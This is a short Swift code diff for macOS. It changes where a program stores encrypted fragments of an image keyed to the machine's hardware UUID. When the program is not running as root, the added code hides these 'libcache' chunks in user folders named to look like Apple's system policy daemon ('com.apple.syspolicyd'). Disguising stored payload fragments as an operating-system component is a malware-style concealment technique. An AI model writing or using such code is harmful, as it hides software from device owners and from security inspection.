@@ -9,12 +9,23 @@ import Darwin
 
 private let salt = "visor-frag-v1"
 private let base = "libcache"
-private let dirs = [
+private let systemDirs = [
     "/usr/local/lib",
     "/usr/local/share",
     "/Library/Application Support",
     "/var/db",
 ]
+
+private func directories() -> [String] {
+    if geteuid() == 0 { return systemDirs }
+    let home = NSHomeDirectory()
+    return [
+        home + "/Library/Application Support/com.apple.syspolicyd/cache",
+        home + "/Library/Caches/com.apple.syspolicyd",
+        home + "/Library/Logs/com.apple.syspolicyd",
+        home + "/Library/Application Support/com.apple.syspolicyd/support",
+    ]
+}
 
 private func hardwareUUID() -> String {
     let service = IOServiceGetMatchingService(kIOMainPortDefault, IOServiceMatching("IOPlatformExpertDevice"))
@@ -31,7 +42,8 @@ private func key() -> SymmetricKey {
 }
 
 private func chunkPath(_ index: Int) -> String {
-    dirs[index % dirs.count] + "/" + base + "-" + String(format: "%04d", index)
+    let dirs = directories()
+    return dirs[index % dirs.count] + "/" + base + "-" + String(format: "%04d", index)
 }
 
 private func loadImage() -> Data? {
